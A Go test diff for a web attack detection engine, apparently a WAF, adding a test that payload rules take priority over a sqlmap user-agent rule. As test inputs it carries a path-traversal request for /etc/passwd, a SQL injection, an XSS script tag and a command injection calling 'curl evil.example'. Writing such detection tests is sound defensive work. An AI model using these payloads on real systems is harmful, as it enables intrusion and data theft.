@@ -88,6 +88,33 @@ func TestBuiltinRulesMatchHighConfidenceAttacks(t *testing.T) {
 	}
 }
 
+// 判定顺序：扫描器 UA 是最后的兜底规则，不能提前短路排在前面的高危载荷。
+func TestBuiltinRuleOrderPrefersHighRiskFindings(t *testing.T) {
+	runtime := testRuntime(t, nil)
+
+	cases := []struct {
+		name   string
+		target string
+		rule   string
+	}{
+		{name: "扫描器 UA 探测敏感路径", target: "/wp-admin/index.php", rule: RuleProbePath},
+		{name: "扫描器 UA 携带路径穿越", target: "/api/file?path=../../etc/passwd", rule: RulePathTraversal},
+		{name: "扫描器 UA 携带 SQL 注入", target: "/api/users?q=union+select+password+from+users", rule: RuleSQLInjection},
+		{name: "扫描器 UA 携带 XSS", target: "/api/users?q=%3Cscript%3Ealert(1)%3C%2Fscript%3E", rule: RuleXSS},
+		{name: "扫描器 UA 携带命令注入", target: "/api/run?cmd=;curl+evil.example", rule: RuleCommandInjection},
+	}
+
+	for _, tc := range cases {
+		t.Run(tc.name, func(t *testing.T) {
+			req := httptest.NewRequest(http.MethodGet, tc.target, nil)
+			req.Header.Set("User-Agent", "sqlmap/1.7")
+			hit := runtime.EvaluateMeta(req, "203.0.113.9")
+			require.NotNil(t, hit)
+			assert.Equal(t, tc.rule, hit.RuleID, "高危载荷应优先于扫描器 UA 定性")
+		})
+	}
+}
+
 func TestBuiltinRulesIgnoreLegitimateTraffic(t *testing.T) {
 	runtime := testRuntime(t, nil)
 	legitimate := []string{
